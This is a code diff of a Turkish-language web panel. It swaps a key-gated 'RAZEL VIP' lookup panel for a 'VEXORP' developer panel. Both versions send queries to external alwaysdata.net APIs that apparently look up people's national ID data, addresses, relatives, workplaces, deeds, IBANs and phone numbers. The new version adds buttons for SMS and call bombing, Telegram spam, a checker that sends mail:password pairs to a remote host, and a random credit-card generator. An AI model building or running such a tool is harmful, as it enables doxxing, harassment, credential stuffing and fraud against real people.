@@ -3,146 +3,115 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>RAZEL - VIP Sorgu Paneli</title>
-    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <title>VEXORP | Developer Panel v2.0</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css">
     <style>
-        :root { --bg: #0d0d0d; --side: #161616; --accent: #00ff00; --text: #e0e0e0; }
-        body { margin: 0; background: var(--bg); color: var(--text); font-family: 'Inter', sans-serif; overflow-x: hidden; }
-        #key-screen { position: fixed; inset: 0; background: var(--bg); display: flex; align-items: center; justify-content: center; z-index: 10000; }
-        .key-card { background: var(--side); padding: 40px; border-radius: 15px; border: 1px solid #333; text-align: center; width: 90%; max-width: 400px; }
-        .sidebar { width: 280px; background: var(--side); height: 100vh; border-right: 1px solid #222; position: fixed; left: -280px; transition: 0.3s; z-index: 999; display: flex; flex-direction: column; }
-        .sidebar.active { left: 0; }
-        .logo-area { padding: 25px 20px; font-size: 18px; font-weight: bold; color: var(--accent); border-bottom: 1px solid #222; text-align: center; }
-        .mobile-header { display: none; background: var(--side); padding: 15px; border-bottom: 1px solid #222; position: sticky; top: 0; z-index: 998; align-items: center; }
-        .hamburger { font-size: 24px; color: var(--accent); cursor: pointer; margin-right: 15px; }
-        .nav-links { flex: 1; padding-top: 10px; overflow-y: auto; }
-        .nav-item { padding: 10px 20px; display: flex; align-items: center; cursor: pointer; transition: 0.2s; color: #bbb; border-left: 4px solid transparent; font-size: 13px; }
-        .nav-item i { width: 25px; font-size: 15px; }
-        .nav-item:hover, .nav-item.active { background: #222; color: #fff; border-left-color: var(--accent); }
-        .main { margin-left: 0; padding: 20px; transition: 0.3s; }
-        @media (min-width: 992px) { .sidebar { left: 0; } .main { margin-left: 280px; } }
-        @media (max-width: 991px) { .mobile-header { display: flex; } }
-        .container { background: var(--side); padding: 25px; border-radius: 12px; border: 1px solid #222; margin-top: 20px; }
-        input { width: 100%; padding: 15px; background: #000; border: 1px solid #333; color: var(--accent); border-radius: 8px; margin: 5px 0; outline: none; box-sizing: border-box; }
-        button { width: 100%; padding: 15px; background: var(--accent); border: none; color: #000; font-weight: bold; border-radius: 8px; cursor: pointer; margin-top: 10px; }
-        .result { margin-top: 25px; background: #000; border-radius: 10px; padding: 20px; border: 1px dashed var(--accent); display: none; }
-        pre { white-space: pre-wrap; word-wrap: break-word; font-size: 13px; color: var(--accent); margin: 0; font-family: 'Courier New', monospace; }
-        #overlay { display: none; position: fixed; inset: 0; background: rgba(0,0,0,0.7); z-index: 990; }
-        #overlay.active { display: block; }
+        :root { --main: #ff004c; --bg: #080808; --card: #121212; --text: #dcdcdc; }
+        body { background: var(--bg); color: var(--text); font-family: 'Segoe UI', sans-serif; display: flex; margin: 0; }
+        
+        /* Sidebar */
+        .sidebar { width: 250px; background: #000; height: 100vh; position: fixed; border-right: 1px solid #222; padding: 20px; }
+        .sidebar h2 { color: #fff; text-align: center; margin-bottom: 30px; font-size: 20px; }
+        .sidebar h2 span { color: var(--main); }
+        .sidebar .nav-item { padding: 12px; color: #888; cursor: pointer; border-radius: 5px; margin-bottom: 5px; transition: 0.3s; }
+        .sidebar .nav-item:hover { background: #1a1a1a; color: #fff; }
+
+        /* Main Content */
+        .content { margin-left: 250px; flex: 1; padding: 30px; }
+        header { background: var(--card); padding: 15px 25px; border-radius: 10px; display: flex; justify-content: space-between; align-items: center; margin-bottom: 25px; border: 1px solid #222; }
+        .badge { background: var(--main); color: #fff; padding: 4px 10px; border-radius: 4px; font-size: 11px; font-weight: bold; }
+
+        /* Controls */
+        .input-box { background: var(--card); padding: 20px; border-radius: 10px; border: 1px solid #222; margin-bottom: 20px; }
+        input { width: 100%; background: #1a1a1a; border: 1px solid #333; padding: 12px; color: #fff; border-radius: 6px; margin-bottom: 15px; outline: none; }
+        input:focus { border-color: var(--main); }
+        
+        .btn-grid { display: grid; grid-template-columns: repeat(auto-fill, minmax(180px, 1fr)); gap: 10px; }
+        button { background: #1a1a1a; color: #fff; border: 1px solid #333; padding: 10px; border-radius: 5px; cursor: pointer; font-size: 13px; transition: 0.2s; }
+        button:hover { background: var(--main); border-color: var(--main); }
+
+        /* Terminal */
+        .terminal { background: #000; border: 1px solid #333; border-radius: 10px; overflow: hidden; }
+        .term-head { background: #1a1a1a; padding: 8px 15px; font-size: 12px; color: #666; }
+        .term-body { padding: 20px; height: 350px; overflow-y: auto; font-family: 'Consolas', monospace; color: #00ff88; white-space: pre-wrap; font-size: 14px; }
     </style>
 </head>
 <body>
 
-    <div id="key-screen">
-        <div class="key-card">
-            <i class="fa-solid fa-crown" style="font-size: 40px; color: var(--accent); margin-bottom: 20px;"></i>
-            <h3>RAZEL VIP GİRİŞ</h3>
-            <input type="password" id="main-key" placeholder="Anahtarınızı girin...">
-            <button onclick="checkKey()">GİRİŞ YAP</button>
-        </div>
+    <div class="sidebar">
+        <h2>VEXORP <span>SANAL</span></h2>
+        <div class="nav-item"><i class="fas fa-home"></i> Ana Panel</div>
+        <div class="nav-item"><i class="fas fa-terminal"></i> API Console</div>
     </div>
 
-    <div class="mobile-header" id="mob-head" style="display:none;">
-        <i class="fa-solid fa-bars hamburger" onclick="toggleMenu()"></i>
-        <span>RAZEL VIP PANEL</span>
-    </div>
+    <div class="content">
+        <header>
+            <div><i class="fas fa-code"></i> Developer Panel</div>
+            <div style="text-align: right;">
+                <div style="font-weight: bold;">Developer</div>
+                <div class="badge">ELİT KIRMIZI</div>
+            </div>
+        </header>
 
-    <div id="overlay" onclick="toggleMenu()"></div>
-
-    <div class="sidebar" id="sidebar-ui">
-        <div class="logo-area">RAZEL DEVELOPER VIP</div>
-        <div class="nav-links">
-            <div class="nav-item active" onclick="tab('tcpro')"><i class="fa-solid fa-id-card"></i> TC Sorgu PRO</div>
-            <div class="nav-item" onclick="tab('adsoyadpro')"><i class="fa-solid fa-user-tag"></i> Ad Soyad PRO</div>
-            <div class="nav-item" onclick="tab('ailepro')"><i class="fa-solid fa-people-group"></i> Aile PRO</div>
-            <div class="nav-item" onclick="tab('soyagaci')"><i class="fa-solid fa-sitemap"></i> Soyağacı VIP</div>
-            <div class="nav-item" onclick="tab('adrespro')"><i class="fa-solid fa-map-location-dot"></i> Adres PRO</div>
-            <div class="nav-item" onclick="tab('isyeri')"><i class="fa-solid fa-building"></i> İşyeri Sorgu</div>
-            <div class="nav-item" onclick="tab('isyeriark')"><i class="fa-solid fa-user-group"></i> İş Arkadaşı</div>
-            <div class="nav-item" onclick="tab('tapu')"><i class="fa-solid fa-house-chimney"></i> Tapu VIP</div>
-            <div class="nav-item" onclick="tab('iban')"><i class="fa-solid fa-credit-card"></i> IBAN Çözücü</div>
-            <div class="nav-item" onclick="tab('gncloperator')"><i class="fa-solid fa-tower-cell"></i> Güncel Operatör</div>
-            <div class="nav-item" onclick="tab('tcgsm')"><i class="fa-solid fa-mobile-screen"></i> TC-GSM VIP</div>
-            <div class="nav-item" onclick="tab('gsmtc')"><i class="fa-solid fa-phone"></i> GSM-TC VIP</div>
+        <div class="input-box">
+            <input type="text" id="mainParam" placeholder="TC, Telefon (5xx...), Mail veya IP giriniz...">
+            
+            <div class="btn-grid">
+                <button onclick="run('tc')">TC Sorgu</button>
+                <button onclick="run('adres')">Adres Sorgu</button>
+                <button onclick="run('gsm_tc')">GSM to TC</button>
+                <button onclick="run('tc_gsm')">TC to GSM</button>
+                <button onclick="run('sulale')">Sülale Sorgu</button>
+                <button onclick="run('isyeri')">İşyeri Sorgu</button>
+                <button onclick="run('sms_bom')">SMS Bomber</button>
+                <button onclick="run('call_bom')">Call Bomber</button>
+                <button onclick="run('tg_spam')">TG Spam</button>
+                <button onclick="run('ip_sorgu')">IP Sorgu</button>
+                <button onclick="run('tabii')">Tabii Checker</button>
+                <button onclick="run('cc')">Random CC</button>
+            </div>
         </div>
-    </div>
 
-    <div class="main" id="content-ui" style="display:none;">
-        <h2 id="title">TC Sorgulama PRO</h2>
-        <div class="container">
-            <div id="inputs"><input type="text" id="v1" placeholder="TC Kimlik Numarası"></div>
-            <button onclick="sorgula()">SORGULA</button>
+        <div class="terminal">
+            <div class="term-head">VEXORP_OUTPUT_LOG.txt</div>
+            <div id="log" class="term-body">Komut bekleniyor...</div>
         </div>
-        <div id="res-box" class="result"><pre id="output"></pre></div>
     </div>
 
     <script>
-        let mode = 'tcpro';
-        const apiBase = "https://punisherapi.alwaysdata.net/apiservices";
+        async function run(action) {
+            const val = document.getElementById('mainParam').value;
+            const log = document.getElementById('log');
+            let url = "";
 
-        function checkKey() {
-            if(document.getElementById('main-key').value === "RAZELTHEBEST") {
-                document.getElementById('key-screen').style.display = 'none';
-                document.getElementById('content-ui').style.display = 'block';
-                if(window.innerWidth < 992) document.getElementById('mob-head').style.display = 'flex';
-            } else { alert("Hatalı Anahtar!"); }
-        }
-
-        function toggleMenu() {
-            document.getElementById('sidebar-ui').classList.toggle('active');
-            document.getElementById('overlay').classList.toggle('active');
-        }
-
-        function tab(m) {
-            mode = m;
-            document.querySelectorAll('.nav-item').forEach(i => i.classList.remove('active'));
-            event.currentTarget.classList.add('active');
-            document.getElementById('title').innerText = event.currentTarget.innerText;
-            if(window.innerWidth < 992) toggleMenu();
-            
-            const inp = document.getElementById('inputs');
-            if(m === 'adsoyadpro') {
-                inp.innerHTML = `
-                    <input id="ad" placeholder="Ad">
-                    <input id="so" placeholder="Soyad">
-                    <input id="il" placeholder="İl">
-                `;
-            } else if(m === 'iban') {
-                inp.innerHTML = `<input id="v1" placeholder="IBAN Girin (TR...)">`;
-            } else if(m === 'gncloperator' || m === 'gsmtc') {
-                inp.innerHTML = `<input id="v1" placeholder="Telefon Numarası (5xx...)">`;
-            } else {
-                inp.innerHTML = `<input id="v1" placeholder="Sorgulanacak TC">`;
-            }
-        }
-
-        async function sorgula() {
-            let url = `${apiBase}/${mode}.php?`;
-            
-            if(mode === 'adsoyadpro') {
-                const ad = document.getElementById('ad').value;
-                const so = document.getElementById('so').value;
-                const il = document.getElementById('il').value;
-                url += `ad=${ad}&soyad=${so}&il=${il}`;
-            } else if(mode === 'iban') {
-                url += `iban=${document.getElementById('v1').value}`;
-            } else if(mode === 'gncloperator') {
-                url += `numara=${document.getElementById('v1').value}`;
-            } else if(mode === 'gsmtc') {
-                url += `gsm=${document.getElementById('v1').value}`;
-            } else {
-                url += `tc=${document.getElementById('v1').value}`;
+            if(!val && action !== 'cc') {
+                log.innerHTML = "!!! HATA: Parametre boş olamaz.";
+                return;
             }
 
-            document.getElementById('res-box').style.display = 'block';
-            document.getElementById('output').innerText = "🔄 VIP Sorgu yürütülüyor...";
+            log.innerHTML = ">>> İstek işleniyor: " + action.toUpperCase() + "...";
+
+            switch(action) {
+                case 'tc': url = `https://vexorp-sanal.alwaysdata.net/api/tcsorgu.php?tc=${val}`; break;
+                case 'adres': url = `https://vexorp-sanal.alwaysdata.net/api/adres.php?tc=${val}`; break;
+                case 'gsm_tc': url = `https://vexorp-sanal.alwaysdata.net/api/gsmtc.php?gsm=${val}`; break;
+                case 'tc_gsm': url = `https://vexorp-sanal.alwaysdata.net/api/tcgsm.php?tc=${val}`; break;
+                case 'sulale': url = `https://vexorp-sanal.alwaysdata.net/api/sulale.php?tc=${val}`; break;
+                case 'isyeri': url = `https://vexorp-sanal.alwaysdata.net/api/isyeri.php?tc=${val}`; break;
+                case 'sms_bom': url = `https://vexorp-sanal.alwaysdata.net/api/smbom.php?phone=${val}&how=1`; break;
+                case 'call_bom': url = `https://vexorp-sanal.alwaysdata.net/api/callbomb.php?phone=%2B90${val}&how=1`; break;
+                case 'tg_spam': url = `https://vexorp-sanal.alwaysdata.net/api/tgspa.php?phone=%2B90${val}&how=4`; break;
+                case 'ip_sorgu': url = `https://vexorp-sanal.alwaysdata.net/api/ipsorgu.php?ip=${val}`; break;
+                case 'tabii': url = `https://vexorp-sanal.alwaysdata.net/api/tabiichecker.php?mail=${val.split(':')[0] || 'MAIL'}&password=${val.split(':')[1] || 'PASS'}`; break;
+                case 'cc': url = `https://vexorp-sanal.alwaysdata.net/api/rancc.php?amount=10`; break;
+            }
 
             try {
-                const response = await fetch("https://corsproxy.io/?" + encodeURIComponent(url));
-                const data = await response.text();
-                document.getElementById('output').innerText = data;
-            } catch(e) {
-                document.getElementById('output').innerText = "Hata: API sunucusuna bağlanılamadı.";
+                const response = await fetch(url);
+                const data = await response.json();
+                log.innerHTML = ">>> SONUÇ:\n\n" + JSON.stringify(data, null, 4);
+            } catch (e) {
+                log.innerHTML = "!!! BAĞLANTI HATASI: API yanıt vermedi veya CORS engeline takıldı.\nURL: " + url;
             }
         }
     </script>
